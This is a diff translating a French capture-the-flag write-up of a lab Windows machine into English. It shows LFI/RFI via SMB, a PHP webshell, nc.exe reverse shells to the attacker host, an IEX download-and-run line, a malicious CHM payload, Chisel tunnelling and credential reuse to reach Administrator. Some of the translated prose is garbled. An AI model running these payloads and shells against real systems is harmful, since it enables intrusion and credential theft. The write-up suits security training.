@@ -38,21 +38,21 @@ Skills:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/{FDDC6D48-0A83-472B-97D2-D6A5435D14DB}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2481).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.151 -oG allPorts
@@ -60,15 +60,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.151 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{58A19F4B-5FC2-44C6-8072-DD60D1D58649}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard. (80,135,139,445,49667)
+Use the extractPorts function to display open ports in a concise format and copy them to the clipboard. (80,135,139,445,496,67)
 
 <figure><img src="../../../.gitbook/assets/{A9AC10F6-49A6-48B5-BE8C-704DC359D9E6}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap:**
+**Port Version Scan with Nmap:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p80,135,139,445,49667 10.10.10.151 -oN targeted
@@ -80,9 +80,9 @@ nmap -sCV -p80,135,139,445,49667 10.10.10.151 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/{A46BCCC8-15D5-4B86-BF5D-77D3D6A3777A}.png" alt=""><figcaption></figcaption></figure>
 
-**Analyse avec `whatweb` :**
+**Analysis with `whatweb`:**
 
-Nous avons utilisé `whatweb` pour identifier les technologies utilisées par le serveur web :
+We used `whatweb` to identify the technologies used by the web server:
 
 {% code overflow="wrap" fullWidth="false" %}
 ```bash
@@ -93,23 +93,23 @@ http://10.10.10.151 [200 OK] Bootstrap[3.0.0], Country[RESERVED][ZZ], HTML5, HTT
 
 ## **Vulnerability LFI :**
 
-Sur la page de changement de langue, il y avait un paramètre `lang` permettant de charger des fichiers PHP différents selon la langue choisie.
+On the language change page, there was a `lang` parameter for loading different PHP files according to the language chosen.
 
 <figure><img src="../../../.gitbook/assets/image (2483).png" alt="" width="366"><figcaption></figcaption></figure>
 
-Nous avons testé avec un fichier système local :
+We tested with a local system file:
 
 ```url
 http://10.10.10.151/blog/?lang=\Windows\System32\drivers\etc\hosts
 ```
 
-* Ce qui nous a permis d'afficher le contenu du fichier `hosts`.
+* This allowed us to display the contents of the `hosts` file.
 
 <figure><img src="../../../.gitbook/assets/{CC466D14-D0E1-4C0A-BB7B-AEB791A681CB}.png" alt=""><figcaption></figcaption></figure>
 
-**Tentatives de lecture de fichiers sensibles avec `php://filter` :**
+**Sensitive File Read Attempts with `php://filter`:**
 
-Nous avons tenté d'exploiter le LFI pour lire le fichier `index.php` du serveur web Microsoft IIS situé dans `\inetpub\wwwroot\index.php`, mais l'exploitation via `php://filter` n'a pas fonctionné.
+We tried to use the LFI to read the `index.php` file of the Microsoft IIS web server located in `\inetpub\wwwroot\index.php`, but the operation via `php://filter` did not work.
 
 <figure><img src="../../../.gitbook/assets/{AEB894E3-AD72-4E6B-93DA-220BA22330D4}.png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -121,9 +121,9 @@ php://filter/convet.base64-encode/ressource=\inetpub\wwwroot\index.php
 
 ### Remote File Inclusion (RFI) \[Failed]
 
-#### Test de RFI via serveur web distant :
+#### RFI test via remote web server:
 
-Nous avons tenté de charger un fichier distant via l'URL `?lang=http://10.10.14.3/index.html` en pointant vers notre serveur web local avec Python3.
+We tried to load a remote file via the `?lang=http://10.10.14.3/index.html` URL by pointing to our local web server with Python3.
 
 ```bash
 python3 -m http.server 80
@@ -133,33 +133,33 @@ python3 -m http.server 80
 ?lang=http://10.10.14.3/index.html
 ```
 
-mais cela n'a pas fonctionné.
+But it didn't work.
 
 <figure><img src="../../../.gitbook/assets/{264F5A3B-1949-4DF5-A1B7-C15A83A37390}.png" alt="" width="518"><figcaption></figcaption></figure>
 
 ## Remote File Inclusion (SMB Server)
 
-**Création d'un serveur SMB:**
+**Create SMB server:**
 
-Nous avons créé un serveur SMB local à l'aide de `smbserver.py` et partagé le répertoire courant :
+We created a local SMB server using `smbserver.py` and shared the current directory:
 
 ```bash
 smbserver.py share $(pwd) -smb2support
 ```
 
-Ensuite, nous avons tenté de charger un fichier à partir du serveur SMB en modifiant le paramètre `lang`
+Then we tried to load a file from the SMB server by changing the `lang` parameter
 
 ```bash
 ?lang=\10.10.14.3\share\index.html
 ```
 
-* Cette fois, le serveur a correctement interprété notre fichier `index.html`, affichant son contenu ("Hello World").
+* This time, the server correctly interpreted our `index.html` file, displaying its content ("Hello World").
 
 <figure><img src="../../../.gitbook/assets/image (2484).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Création d'un fichier webshell PHP (`cmd.php)`**
+**Create a PHP webshell file (`cmd.php)`**
 
-Nous avons créé un fichier `cmd.php` sur notre serveur SMB pour exécuter des commandes à distance via le paramètre `cmd` :
+We created a `cmd.php` file on our SMB server to execute remote commands via the `cmd` parameter:
 
 ```bash
 <?php
@@ -167,13 +167,13 @@ echo "<pre>" . shell_exec($_GET['cmd']) . "</pre>";
 ?>
 ```
 
-**Exécution de commandes via SMB**
+** Order execution via SMB**
 
 ```bash
 \\10.10.14.3\share\cmd.php&cmd=<command>
 ```
 
-En utilisant l'URL suivante, nous avons exécuté la commande `whoami` :
+Using the following URL, we executed the `whoami` command:
 
 ```bash
 \\10.10.14.3\share\cmd.php&cmd=whoami
@@ -183,65 +183,65 @@ En utilisant l'URL suivante, nous avons exécuté la commande `whoami` :
 
 ### Reverse Shell (nc.exe)
 
-**Téléchargement de `nc.exe` pour reverse shell :**\
-Nous avons récupéré le binaire `nc.exe` depuis les outils de fuzzing dans `/usr/share/SecLists/Web-Shells/FuzzDB/nc.exe` et l'avons copié dans le répertoire de travail.
+**Download `nc.exe` for shell reverse:**\
+We recovered the `nc.exe` binary from the running tools in `/usr/share/SecLists/Web-Shells/FuzzDB/nc.exe` and copied it to the working directory.
 
 ```bash
 locate nc.exe 
 cp /usr/share/SecLists/Web-Shells/FuzzDB/nc.exe .
 ```
 
-**Écoute sur le port 443 :**\
-Nous avons mis en place un listener avec `nc` pour écouter sur le port 443 :
+**Listen to port 443:**\
+We set up a lister with `nc` to listen on port 443:
 
 ```bash
 rlwrap nc -nvlp 443
 ```
 
-**Exécution du reverse shell via SMB :**\
-Nous avons ensuite lancé un reverse shell en pointant le paramètre `cmd` vers notre fichier
+**Execution of the reverse shell via SMB:**\
+We then launched a shell reverse by pointing the `cmd` parameter to our file
 
 ```
 ?lang=\\10.10.14.3\share\cmd.php&cmd=\\10.10.14.3\share\nc.exe -e cmd 10.10.14.3 443
 ```
 
-Nous avons ainsi obtenu un reverse shell vers notre machine.
+So we got a shell reverse to our machine.
 
 <figure><img src="../../../.gitbook/assets/{54444252-CE2B-492D-8A2D-7B143D3AB383}.png" alt="" width="563"><figcaption></figcaption></figure>
 
 ## Privilege Escalation
 
-**Recherche de fichiers sensibles :**\
-Nous avons cherché des informations sensibles dans les fichiers PHP et avons trouvé le fichier `db.php` contenant des identifiants pour la base de données :
+**Search for sensitive files:**\
+We searched for sensitive information in PHP files and found the `db.php` file containing database credentials:
 
 * Utilisateur : `dbuser`
-* Mot de passe : `36mEAhz/B8xQ~2VM`
+* Password: `36mEAhz/B8xQ~2VM`
 
 <figure><img src="../../../.gitbook/assets/image (2486).png" alt=""><figcaption></figcaption></figure>
 
-**Validation des identifiants pour un autre utilisateur :**
+**Validation of credentials for another user:**
 
 <figure><img src="../../../.gitbook/assets/image (2487).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Nous avons découvert un autre utilisateur nommé **Chris** en plus de l'utilisateur **Administrator**. Nous avons utilisé **CrackMapExec** pour valider si les identifiants de `Chris` étaient valides :
+We discovered another user named **Chris** in addition to the user **Administrator**. We used **CrackMapExec** to validate if `Chris` credentials were valid:
 
 ```bash
 crackmapexec smb 10.10.10.151 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 ```
 
-* La connexion a réussi.
+* The connection was successful.
 
 <figure><img src="../../../.gitbook/assets/image (2488).png" alt=""><figcaption></figcaption></figure>
 
-**Vérification des privilèges de l'utilisateur "Chris" :**
+**Verify the privileges of user "Chris":**
 
-* Nous avons observé que l'utilisateur `Chris` appartenait au groupe **Remote Management User**, ce qui lui permet de se connecter à distance.
+* We observed that the user `Chris` belonged to the **Remote Management User** group, allowing him to connect remotely.
 
 <figure><img src="../../../.gitbook/assets/image (2489).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts:**
+** Analysis of open ports:**
 
-Le port nécessaire pour la connexion à distance (port 5985, utilisé par WinRM) n'était pas ouvert en externe, mais l'était en interne. Nous avons utilisé `netstat` pour vérifier les ports en écoute sur la machine cible :
+The port required for the remote connection (port 5985, used by WinRM) was not open externally, but internal. We used `netstat` to check listening ports on the target machine:
 
 ```bash
 netstat -an | findstr "LISTEN"
@@ -253,19 +253,19 @@ netstat -an | findstr "LISTEN"
 
 ### 1. PowerShell
 
-Nous avons lancé PowerShell sur notre machine d'attaque :
+We launched PowerShell on our attack machine:
 
 ```bash
 powershell
 ```
 
-Nous avons récupéré le nom de l'environnement Windows avec la commande `hostname`, et avons constaté que le nom d'hôte était `Sniper`.
+We recovered the name of the Windows environment with the command `hostname`, and found that the host name was `Sniper`.
 
 ```powershell
 hostname
 ```
 
-Ensuite, nous avons créé une variable pour l'utilisateur `Chris` et une autre pour le mot de passe en utilisant `ConvertTo-SecureString` :
+Then we created a variable for the user `Chris` and another for the password using `ConvertTo-SecureString`:
 
 ```powershell
 $user = "Sniper\Chris"
@@ -275,31 +275,31 @@ $user = "Sniper\Chris"
 $password = ConvertTo-SecureString '36mEAhz/B8xQ~2VM' -AsPlainText -Force
 ```
 
-Puis, nous avons créé un objet `PSCredential` pour pouvoir exécuter des commandes à distance sur la machine cible :
+Then we created a `PSCredential` object to be able to execute remote commands on the target machine:
 
 ```bash
 $cred = New-Object System.Management.Automation.PSCredential($user, $password)
 ```
 
-**Exécution de commandes à distance :**\
-Nous avons utilisé la commande suivante pour exécuter `whoami` à distance et valider l'accès :
+**Execution of remote controls:**\
+We used the following command to run `whoami` remotely and validate access:
 
 ```powershell
 Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {whoami}
 ```
 
-* Cela nous a permis de confirmer que nous étions bien connectés en tant que **Chris**.
+* This allowed us to confirm that we were well connected as **Chris**.
 
 <figure><img src="../../../.gitbook/assets/{C164E196-15F9-47E9-8181-332E588D62FD}.png" alt=""><figcaption></figcaption></figure>
 
 **Reverse shell :**\
-Pour obtenir un accès complet au système, nous avons mis en place un listener sur le port 4444 :
+To obtain full access to the system, we put in place a lister at port 4444:
 
 ```bash
 rlwrap nc -nlvp 4444
 ```
 
-Ensuite, nous avons exécuté un reverse shell en utilisant `nc.exe` depuis notre serveur SMB :
+Then we ran a shell reverse using `nc.exe` from our SMB server:
 
 {% code overflow="wrap" %}
 ```powershell
@@ -313,8 +313,8 @@ Invoke-Command -Credential $cred -ComputerName Sniper -ScriptBlock {\\10.10.14.3
 
 {% embed url="https://github.com/jpillora/chisel/releases" %}
 
-**Téléchargement et préparation des fichiers :**\
-Nous avons téléchargé les fichiers **Chisel** compressés, à savoir :
+**Download and prepare files:**\
+We downloaded the compressed **Chisel** files, namely:
 
 * `chisel-linux`
 * `chisel-windows.exe`
@@ -323,7 +323,7 @@ Nous avons téléchargé les fichiers **Chisel** compressés, à savoir :
 
 {% embed url="https://github.com/jpillora/chisel/releases/download/v1.10.1/chisel_1.10.1_windows_amd64.gz" %}
 
-Après les avoir extraits, nous avons transféré le fichier **Chisel** pour Windows vers la machine cible :
+After extracting them, we transferred the **Chisel** file for Windows to the target machine:
 
 ```bash
 copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
@@ -331,14 +331,14 @@ copy \\10.10.14.3\smb\chisel-windows.exe chisel-windows.exe
 
 <figure><img src="../../../.gitbook/assets/image (2493).png" alt=""><figcaption></figcaption></figure>
 
-**Mise en écoute sur la machine attaquante avec Chisel :**\
-Nous avons lancé **Chisel** en mode serveur sur la machine attaquante sur le port 8888 :
+**Tapping on the attacking machine with Chisel:**\
+We launched **Chisel** in server mode on the attacking machine on port 8888:
 
 ```bash
 ./chisel-linux server -p 8888 -reverse
 ```
 
-Ensuite, sur la machine Windows cible, nous avons exécuté **Chisel** en mode client pour nous connecter à notre machine attaquante et rediriger le port 5985 vers notre machine :
+Then, on the target Windows machine, we executed **Chisel** in client mode to connect to our attacking machine and redirect port 5985 to our machine:
 
 ```bash
 chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
@@ -346,24 +346,24 @@ chisel-windows.exe client 10.10.14.3:8888 R:5985:127.0.0.1:5985
 
 <figure><img src="../../../.gitbook/assets/{67FDA5FA-CB70-4448-A6D8-C4DFFDA14342}.png" alt=""><figcaption></figcaption></figure>
 
-**Vérification du port redirigé avec `lsof` :**\
-Nous avons vérifié que le port 5985 était bien en écoute après la redirection avec la commande :
+**Redirected port verification with `lsof`:**\
+We checked that port 5985 was well tuned after redirection with the command:
 
 <figure><img src="../../../.gitbook/assets/image (2494).png" alt=""><figcaption></figcaption></figure>
 
-**Connexion avec WinRM :**\
-Nous avons utilisé **CrackMapExec** pour tester la connexion via **WinRM** sur le port 5985 redirigé :
+**Login with WinRM:**\
+We used **CrackMapExec** to test the connection via **WinRM** on port 5985 redirected:
 
 ```bash
 crackmapexec winrm 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 ```
 
-* Nous avons obtenu le symbole **pwned**, confirmant que nous avions réussi à accéder à la machine via WinRM.
+* We got the symbol **pwned**, confirming that we had managed to access the machine via WinRM.
 
 <figure><img src="../../../.gitbook/assets/{7D3C96BD-38E1-4A27-ABBD-256E01F7E278}.png" alt=""><figcaption></figcaption></figure>
 
-**Connexion finale avec Evil-WinRM :**\
-Enfin, nous avons utilisé **Evil-WinRM** pour obtenir un shell à distance en tant que **Chris** :
+**Final connection with Evil-WinRM:**\
+Finally, we used **Evil-WinRM** to obtain a remote shell as **Chris**:
 
 ```bash
 evil-winrm -i 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
@@ -373,31 +373,31 @@ evil-winrm -i 10.10.14.3 -u 'Chris' -p '36mEAhz/B8xQ~2VM'
 
 <figure><img src="../../../.gitbook/assets/{28DB7A19-C223-4B29-9A72-A37E0D642FA8}.png" alt=""><figcaption></figcaption></figure>
 
-**Exploration du répertoire "docs" :**\
-Dans la racine de **Windows**, nous avons trouvé un dossier **docs** contenant un fichier `note.txt` avec le message suivant :
+**Exploration of the directory "docs":**\
+In the root of **Windows**, we found a folder **docs** containing a `note.txt` file with the following message:
 
 <figure><img src="../../../.gitbook/assets/image (2495).png" alt=""><figcaption></figcaption></figure>
 
 > Salut Chris,
 >
-> Tes compétences en PHP sont vraiment mauvaises. Contacte Yamitenshi pour qu'il t'apprenne à l'utiliser, puis corrige le site car il y a beaucoup de bugs dessus. J'espère aussi que tu as préparé la documentation pour notre nouvelle application. Dépose-la ici quand tu auras terminé.
+> Your PHP skills are really bad. Contact Yamitenshi to teach you how to use it, then fix the site because there are a lot of bugs on it. I also hope you prepared the documentation for our new application. Put her down here when you're done.
 >
 > Cordialement,\
 > Sniper CEO.
 
-**Recherche de la documentation dans le système :**\
-Nous avons cherché la documentation mentionnée par le CEO et l'avons trouvée dans le répertoire **Downloads** sous le fichier **instructions.chm**.
+**Search for documentation in the system:**\
+We looked for the documentation mentioned by the CEO and found it in the **Downloads** directory under the **instructions.chm** file.
 
 <figure><img src="../../../.gitbook/assets/image (2496).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### **Création Fichier CHM malveillant :**
+### **Malicious CHM File Creation:**
 
-Après avoir découvert que le CEO cherchait à consulter des fichiers **CHM** dans le répertoire **docs**, nous avons recherché sur Internet comment créer des fichiers CHM malveillants.
+After finding out that the CEO was looking to view **CHM** files in the **docs** directory, we looked on the Internet for how to create malicious CHM files.
 
 {% embed url="https://github.com/samratashok/nishang/blob/master/Client/Out-CHM.ps1" %}
 
-**Téléchargement de l'outil HTML Help :**\
-Nous avons téléchargé **HTML Help** et utilisé un script PowerShell pour créer un fichier CHM malveillant
+**Download HTML Help Tool:**\
+We downloaded **HTML Help** and used a PowerShell script to create a malicious CHM file
 
 * [HTML Help](https://archive.org/download/htmlhelp/htmlhelp.exe)
 
@@ -405,7 +405,7 @@ Nous avons téléchargé **HTML Help** et utilisé un script PowerShell pour cr�
 IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/samratashok/nishang/refs/heads/master/Client/Out-CHM.ps1')
 ```
 
-Puis, nous avons modifié le script pour exécuter une commande malveillante à distance via **nc.exe** :
+Then we modified the script to execute a remote malicious command via **nc.exe**:
 
 ```bash
 Out-CHM -Payload "\\10.10.14.3\smb\nc.exe -e cmd 10.10.14.3 443" -HHCPath "C:\Program Files (x86)\HTML Help Workshop"
@@ -415,23 +415,23 @@ Out-CHM -Payload "\\10.10.14.3\smb\nc.exe -e cmd 10.10.14.3 443" -HHCPath "C:\Pr
 
 <figure><img src="../../../.gitbook/assets/{D4FF2C78-CD9D-40A8-9E2F-1A38954D0959}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Injection du fichier CHM malveillant dans le répertoire cible :**\
-Nous avons configuré un serveur SMB sur notre machine d’attaque pour transférer le fichier malveillant vers la machine Windows cible :
+**Injection of malicious CHM file into target directory:**\
+We have configured an SMB server on our attack machine to transfer the malicious file to the target Windows machine:
 
 ```bash
 smbserver.py smbFolder $(pwd) -smb2support -username jordan -password jordan1234
 ```
 
-**Connexion au partage SMB depuis la machine victime :**\
-Depuis la machine Windows cible, nous avons monté le partage SMB et copié le fichier malveillant `doc.chm` :
+** Connect to SMB sharing from the victim machine:**\
+From the target Windows machine, we mounted SMB sharing and copied the malicious `doc.chm` file:
 
 ```powershell
 net use x: \\192.168.0.190\smbFolder /user:jordan jordan1234
 copy .\doc.chm x:\doc.chm
 ```
 
-**Mise en écoute pour le reverse shell :**\
-Nous avons lancé un listener sur notre machine attaquante, en attente d’une connexion reverse shell :
+**Tapping for reverse shell:**\
+We launched a lister on our attacking machine, waiting for a reverse shell connection:
 
 ```bash
 rlwrap nc -nlvp 443
@@ -441,8 +441,8 @@ rlwrap nc -nlvp 443
 
 <figure><img src="../../../.gitbook/assets/image (1034).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Problème rencontré :**\
-Bien que le fichier CHM ait été consulté, nous n’avons pas reçu de reverse shell. Cependant, nous avons réussi à capturer un **SMB Relay V2** sur notre serveur. Cela nous a fourni un hash d’authentification pour l’utilisateur `Administrator`
+** Problem encountered:**\
+Although the CHM file was viewed, we did not receive a shell reverse. However, we managed to capture a **SMB Relay V2** on our server. This provided us with a hash of authentication for user `Administrator`
 
 <figure><img src="../../../.gitbook/assets/image (1035).png" alt=""><figcaption></figcaption></figure>
 
@@ -456,9 +456,9 @@ john --wordlist=/usr/share/wordlists/rockyou.txt hash
 
 <figure><img src="../../../.gitbook/assets/{207D90E0-6246-48CB-B5FF-80F5B9BAC1B2}.png" alt=""><figcaption></figcaption></figure>
 
-#### **Connexion en tant qu’administrateur:**
+#### **Login as administrator:**
 
-Avec les identifiants obtenus, nous avons utilisé **Evil-WinRM** pour nous connecter à la machine en tant qu’administrateur :
+With the credentials obtained, we used **Evil-WinRM** to connect to the machine as administrator:
 
 ```bash
 evil-winrm -i 10.10.14.3 -u 'Administrator' -p 'butterfly!#1'
